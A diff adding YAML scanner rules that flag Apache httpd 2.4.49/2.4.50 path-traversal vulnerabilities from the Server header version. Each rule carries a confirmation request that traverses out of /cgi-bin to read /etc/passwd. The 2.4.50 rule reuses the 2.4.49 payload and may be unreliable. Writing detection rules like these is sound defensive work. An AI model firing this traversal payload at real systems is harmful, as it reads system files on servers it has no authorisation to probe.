@@ -1,0 +1,40 @@
+rules:
+  # Apache httpd 2.4.49 path traversal / RCE chain starter
+  # CVE-2021-41773: 2.4.49
+  # CVE-2021-42013: 2.4.50 (path traversal + possible RCE with CGI)
+  - id: V-APACHE-2021-41773
+    product: apache_httpd
+    severity: CRITICAL
+    description: "Apache HTTP Server path traversal (CVE-2021-41773) likely vulnerable based on Server header version."
+    remediation: "Upgrade Apache HTTP Server to 2.4.51+ or apply vendor patches; ensure 'Require all denied' for filesystem paths."
+    header:
+      name: Server
+      regex: '(?i)apache/?\s*([0-9]+\.[0-9]+\.[0-9]+)'
+      version_capture_group: 1
+    vulnerable_versions:
+      any_of:
+        - equals: "2.4.49"
+    confirm:
+      method: GET
+      path: "/cgi-bin/.%2e/.%2e/.%2e/.%2e/etc/passwd"
+      match_body_substrings:
+        - "root:x:"
+
+  - id: V-APACHE-2021-42013
+    product: apache_httpd
+    severity: CRITICAL
+    description: "Apache HTTP Server path traversal (CVE-2021-42013) likely vulnerable based on Server header version."
+    remediation: "Upgrade Apache HTTP Server to 2.4.51+ or apply vendor patches."
+    header:
+      name: Server
+      regex: '(?i)apache/?\s*([0-9]+\.[0-9]+\.[0-9]+)'
+      version_capture_group: 1
+    vulnerable_versions:
+      any_of:
+        - equals: "2.4.50"
+    confirm:
+      method: GET
+      path: "/cgi-bin/.%2e/.%2e/.%2e/.%2e/etc/passwd"
+      match_body_substrings:
+        - "root:x:"
+
